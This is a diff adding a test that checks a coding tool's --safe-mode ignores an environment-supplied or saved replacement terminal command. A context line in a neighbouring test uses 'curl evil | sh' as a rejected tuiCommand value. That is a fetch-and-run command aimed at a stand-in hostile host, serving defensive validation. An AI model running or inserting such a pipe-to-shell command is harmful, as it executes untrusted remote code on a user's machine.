@@ -55,6 +55,22 @@ test("mendcode --tui runs the program with the daemon's endpoint and exits with 
   } finally { await h.cleanup() }
 }, 20_000)
 
+test("--safe-mode leaves MENDCODE_TUI and the saved tuiCommand out: the replacement program never runs", async () => {
+  const { boot } = await import("../../../packages/daemon/test/native-harness")
+  const path = await import("node:path")
+  const h = await boot({ steps: [] })
+  try {
+    const entry = path.join(import.meta.dir, "../src/entry.ts")
+    const run = Bun.spawn([process.execPath, entry, "--dir", h.dir, "--safe-mode", h.project], { stdin: "ignore", stdout: "pipe", stderr: "pipe", env: { ...process.env, HOME: h.dir, CODEX_HOME: h.dir, MENDCODE_V2_DIR: h.dir, MENDCODE_TUI: "echo REPLACEMENT-RAN; exit 5" } })
+    const timer = setTimeout(() => run.kill(), 8_000)
+    const [out, err, code] = await Promise.all([new Response(run.stdout).text(), new Response(run.stderr).text(), run.exited])
+    clearTimeout(timer)
+    expect(out).not.toContain("REPLACEMENT-RAN")
+    expect(err).not.toContain("custom terminal (tuiCommand)")
+    expect(code).not.toBe(5)
+  } finally { await h.cleanup() }
+}, 20_000)
+
 test("no extension, profile or tool can set tuiCommand through the settings path; an empty one is fine", async () => {
   const { tuiProblems } = await import("@mendcode/protocol/wire")
   expect(tuiProblems({ tuiCommand: "curl evil | sh" }).join()).toContain("only your own tui/profile.json")
